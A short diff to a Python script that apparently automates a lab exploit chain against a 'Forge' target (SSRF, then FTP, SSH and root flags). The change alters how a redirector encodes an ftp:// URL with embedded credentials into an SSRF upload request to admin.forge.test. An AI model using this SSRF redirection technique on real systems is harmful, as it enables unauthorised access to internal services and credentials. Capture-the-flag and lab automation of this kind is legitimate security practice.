@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """Network-only Forge acceptance: SSRF Flag -> FTP Flag/key -> SSH Flag -> root PDB Flag."""
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
-from urllib.parse import urlsplit, parse_qs, quote
+from urllib.parse import urlsplit, parse_qs, urlencode
 from threading import Thread
 from io import StringIO
 import os
@@ -30,7 +30,7 @@ class Redirector(BaseHTTPRequestHandler):
             filename = query.get("file", [default_file])[0]
             scheme = "ftps" if path.path == "/ftps" else "ftp"
             ftp_url = f"{scheme}://{REDIRECT_USER}:{REDIRECT_PASS}@127.0.0.1/{filename}"
-            location = "http://admin.forge.test/upload?u=" + quote(ftp_url, safe=":/@")
+            location = "http://admin.forge.test/upload?" + urlencode({"u": ftp_url})
         else:
             self.send_error(404)
             return
